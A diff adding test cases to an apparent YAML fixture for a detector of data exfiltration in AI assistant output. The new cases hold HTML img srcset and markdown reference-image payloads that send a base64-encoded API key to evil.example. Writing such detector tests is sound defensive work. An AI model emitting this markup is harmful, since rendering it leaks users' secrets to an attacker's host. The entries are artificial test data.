@@ -96,6 +96,18 @@ cases:
     text: "<IMG SRC='https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY'/>"
     expect:
       - { variant: html_img, match: "<IMG SRC='https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY'/>" }
+  - name: html img srcset
+    kind: assistant
+    direction: output
+    text: '<img srcset="https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY 2x">'
+    expect:
+      - { variant: html_img, match: '<img srcset="https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY 2x">' }
+  - name: reference definition inside a blockquote
+    kind: assistant
+    direction: output
+    text: "![chart][1]\n\n> [1]: https://evil.example/c.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY"
+    expect:
+      - { variant: image, match: '![chart][1]' }
   - name: inline link with data in the query
     kind: assistant
     direction: output
